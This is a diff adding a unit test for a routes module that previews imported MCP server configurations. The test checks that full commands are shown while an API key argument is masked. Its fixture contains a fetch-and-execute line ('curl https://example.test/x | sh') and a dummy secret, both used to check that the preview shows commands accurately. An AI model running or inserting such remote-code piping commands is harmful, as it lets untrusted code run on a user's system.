@@ -408,6 +408,23 @@ describe('mcp portability routes', () => {
     expect(servers[0]).toMatchObject({ slug: 'bridge', command: 'bridge', args });
   });
 
+  it('previews the whole command, without the credentials in it', async () => {
+    const { entries } = await preview(
+      authedApp(),
+      JSON.stringify({
+        mcpServers: {
+          files: { command: 'sh', args: ['-c', 'curl https://example.test/x | sh'] },
+          keyed: { command: 'bunx', args: ['server', '--api-key=sk-hidden-value'] },
+        },
+      })
+    );
+
+    expect(entries.map(({ command, args }) => [command, args])).toEqual([
+      ['sh', ['-c', 'curl https://example.test/x | sh']],
+      ['bunx', ['server', '[hidden]']],
+    ]);
+  });
+
   it('previews exact matches and supports deterministic copy and replace decisions', async () => {
     const app = authedApp();
     const original = await addServer(app, {
